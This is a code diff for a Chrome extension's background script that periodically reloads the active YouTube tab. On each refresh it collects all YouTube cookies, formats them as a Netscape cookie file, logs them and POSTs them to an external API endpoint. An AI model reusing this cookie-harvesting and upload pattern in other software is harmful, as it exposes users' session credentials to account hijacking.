@@ -1,7 +1,6 @@
 /** @format */
 
-let refreshEnabled = false; // State to track if the refresh system is enabled
-const periodInMinutes = 0.7;
+const periodInMinutes = 0.167; // 10 seconds
 
 // Function to refresh the active YouTube tab
 async function refreshYouTubeTab() {
@@ -12,16 +11,20 @@ async function refreshYouTubeTab() {
     });
 
     if (tab && tab.url.includes("youtube.com")) {
-      await chrome.scripting.executeScript({
-        target: { tabId: tab.id },
-        func: () => {
-          location.reload(); // Refresh the page
-        },
-      });
-      console.log("YouTube tab refreshed.");
+      console.log("Refreshing YouTube tab:", tab.url);
 
-      // Call the uploadCookiesToAPI function 3 seconds after the refresh
-      setTimeout(uploadCookiesToAPI, 3000);
+      // Retrieve cookies and send them to the content script
+      await retrieveCookiesAndSendToContent(tab.id);
+
+      // Refresh the page after a 3-second delay
+      setTimeout(
+        () =>
+          chrome.scripting.executeScript({
+            target: { tabId: tab.id },
+            func: () => location.reload(),
+          }),
+        3000
+      );
     } else {
       console.error("The active tab is not a YouTube page.");
     }
@@ -30,35 +33,71 @@ async function refreshYouTubeTab() {
   }
 }
 
-// Function to log and send YouTube cookies to external API
-async function uploadCookiesToAPI() {
+// Function to retrieve cookies and send them to the content script
+async function retrieveCookiesAndSendToContent(tabId) {
   try {
-    console.log("Attempting to retrieve YouTube cookies...");
+    console.log("Attempting to retrieve cookies from all domains...");
 
-    const youtubeDomains = [
-      ".youtube.com",
-      "youtube.com",
-      ".www.youtube.com",
-      "www.youtube.com",
-      ".ssyoutube.com",
-      "ssyoutube.com",
-      ".m.youtube.com",
-      "m.youtube.com",
-    ];
-    const cookies = [];
+    const youtubeDomains = ["youtube.com", ".youtube.com"];
+    let allCookies = [];
 
     for (const domain of youtubeDomains) {
       const domainCookies = await chrome.cookies.getAll({ domain });
-      cookies.push(...domainCookies);
+      allCookies.push(...domainCookies);
     }
 
-    if (!cookies || cookies.length === 0) {
-      console.error("No YouTube cookies retrieved");
-      return;
+    if (allCookies.length > 0) {
+      const cookiesTxt = prepareCookiesTxt(allCookies);
+      console.log({ cookiesTxt });
+
+      // Call the API to upload cookies
+      await uploadCookiesToAPI(cookiesTxt);
+
+      // Send the message to the content script (if needed)
+      chrome.tabs.get(tabId, (tab) => {
+        if (chrome.runtime.lastError || !tab) {
+          console.error("Could not get tab information or tab was closed.");
+        } else {
+          chrome.tabs.sendMessage(
+            tabId,
+            { action: "uploadCookies", cookiesTxt },
+            (response) => {
+              if (chrome.runtime.lastError) {
+                console.error(
+                  "Could not send message to content script:",
+                  chrome.runtime.lastError
+                );
+              } else {
+                console.log("Message sent successfully to content script.");
+              }
+            }
+          );
+        }
+      });
+    } else {
+      console.error("No YouTube-related cookies found.");
     }
+  } catch (error) {
+    console.error("Error retrieving cookies:", error);
+  }
+}
 
-    console.log("Retrieved YouTube cookies:", cookies);
+// Prepare cookies for .txt format
+function prepareCookiesTxt(cookies) {
+  let cookieData =
+    "# Netscape HTTP Cookie File\n# This is a generated file!\n\n";
+  cookies.forEach((cookie) => {
+    let expiration = cookie.expirationDate
+      ? parseInt(cookie.expirationDate)
+      : 0;
+    cookieData += `${cookie.domain}\t${cookie.hostOnly ? "FALSE" : "TRUE"}\t${cookie.path}\t${cookie.secure ? "TRUE" : "FALSE"}\t${expiration}\t${cookie.name}\t${cookie.value}\n`;
+  });
+  return cookieData;
+}
 
+// Function to upload cookies to API
+async function uploadCookiesToAPI(cookiesTxt) {
+  try {
     const apiUrl = "https://api.video.bhtorah.org/databridge/cookies"; // Replace with your actual API endpoint
 
     const response = await fetch(apiUrl, {
@@ -66,44 +105,41 @@ async function uploadCookiesToAPI() {
       headers: {
         "Content-Type": "application/json",
       },
-      body: JSON.stringify({ cookies }),
+      body: JSON.stringify({ cookies: cookiesTxt }),
     });
 
     if (response.ok) {
-      console.log("YouTube cookies sent to API successfully");
+      console.log("Cookies uploaded to API successfully");
     } else {
-      console.error(
-        "Failed to send YouTube cookies to API:",
-        response.statusText
-      );
+      console.error("Failed to upload cookies to API:", response.statusText);
     }
   } catch (error) {
-    console.error("Error sending YouTube cookies to API:", error);
+    console.error("Error uploading cookies to API:", error);
   }
 }
 
-// Handle toggle requests from the popup
+// Listener to start/stop the refresh process
 chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
   if (message.action === "toggleRefresh") {
-    refreshEnabled = !refreshEnabled; // Toggle the refresh state
-    sendResponse({ success: true, enabled: refreshEnabled });
-
-    if (refreshEnabled) {
-      chrome.alarms.create("refreshYouTubeTabAlarm", {
-        periodInMinutes,
-      });
+    if (message.enable) {
+      chrome.alarms.create("refreshYouTubeTabAlarm", { periodInMinutes });
       console.log("Auto-refresh enabled");
     } else {
       chrome.alarms.clear("refreshYouTubeTabAlarm");
       console.log("Auto-refresh disabled");
     }
+    sendResponse({ success: true });
+  } else if (message.action === "stopRefresh") {
+    chrome.alarms.clear("refreshYouTubeTabAlarm");
+    console.log("Auto-refresh stopped");
+    sendResponse({ success: true });
   }
   return true;
 });
 
-// Respond to the alarm
+// Alarm listener to trigger the refresh
 chrome.alarms.onAlarm.addListener((alarm) => {
-  if (alarm.name === "refreshYouTubeTabAlarm" && refreshEnabled) {
+  if (alarm.name === "refreshYouTubeTabAlarm") {
     refreshYouTubeTab();
   }
 });
